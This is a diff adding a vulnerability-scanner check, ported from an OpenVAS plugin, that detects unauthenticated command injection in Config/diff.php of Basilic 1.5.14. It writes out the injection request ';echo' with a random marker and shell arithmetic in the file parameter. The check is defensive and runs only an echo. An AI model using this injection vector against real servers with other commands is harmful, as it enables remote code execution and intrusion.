@@ -1,0 +1,93 @@
+# Basilic <= 1.5.14 — command injection in Config/diff.php (BID 54234, 2012)
+#
+# Config/diff.php of the Basilic bibliography manager passes the file parameter to a shell command
+# line (a diff of two versions), so ";<cmd>" in file runs the command and its output is part of the
+# reply. No CVE is assigned.
+#
+# Detection (QoD 97, confirmed command execution): Config/diff.php (under /basilic and the web root)
+# must answer 200; then
+#   GET <dir>/Config/diff.php?file=;echo%20NOCTIS<random>$((<a>%2b<b>))&new=1&old=2
+# is sent verbatim and the reply must contain NOCTIS<random><a+b>, which only a shell evaluating the
+# parameter can produce (the "+" is sent as %2b, PHP would turn a bare "+" into a space). A page that
+# merely reflects the parameter shows the unexpanded $((a+b)) text. The only command run is an echo.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_basilic_54234.nasl (GPL-2.0-only), which runs "id"-style
+# commands. Improvement over the NVT: a per-run computed marker instead of command-output patterns.
+uid: f9458ca7-1d46-4579-8d74-fc504271ee4d
+name: "Basilic Config/diff.php file parameter command injection"
+description: |
+  Detects the command injection in Config/diff.php of Basilic 1.5.14 and earlier, where the file
+  parameter reaches a shell command line.
+
+  The test first checks that Config/diff.php answers (under /basilic and at the web root). It then
+  requests it with a file value that appends an echo of a random marker with a shell arithmetic
+  expansion of two random numbers. The vulnerability is reported when the reply contains the marker
+  followed by the computed sum, which only a shell evaluating the parameter can produce. The only
+  command run is the echo.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [basilic, php, command-injection, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2012/gb_basilic_54234.nasl (GPL-2.0-only); BID 54234
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 900000);
+      let b = rand_int(100000, 900000);
+      let marker = "NOCTIS" + rand_hex(4);
+      #{ cmd: "echo " + marker + "$((" + a.to_string() + "+" + b.to_string() + "))",
+         enc: "echo%20" + marker + "$((" + a.to_string() + "%2b" + b.to_string() + "))",
+         token: marker + (a + b).to_string() }
+    store_as: q
+
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/basilic", ""]
+      var: adir
+
+  - id: init-rce
+    action: set_var
+    var_name: rce
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/Config/diff.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: landing
+
+  - id: inject
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "landing.status == 200"
+    send: "GET {{adir}}/Config/diff.php?file=;{{q.enc}}&new=1&old=2 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: rce
+
+  - id: report
+    action: match
+    source: rce.banner
+    pattern: "NOCTIS[0-9a-f]{8}[0-9]{6,7}"
+    condition: 'rce.connected == true && type_of(rce.banner) == "string" && stridx(rce.banner, q.token) >= 0'
+    on_match:
+      finding:
+        title: "Basilic Config/diff.php file parameter command injection"
+        description: "Config/diff.php of this Basilic installation ran a command appended to the file parameter: an echo of a random marker with a shell arithmetic expansion of two random numbers came back with their sum, so an attacker can run commands on the server without authentication."
+        remediation: "Remove or protect Config/diff.php (deny access to the Config directory) and move to a maintained bibliography manager; Basilic 1.5.14 is not fixed."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Config/diff.php under '{{adir}}' answered the file parameter command '{{q.cmd}}' with the computed token {{q.token}}"
+      stop: true
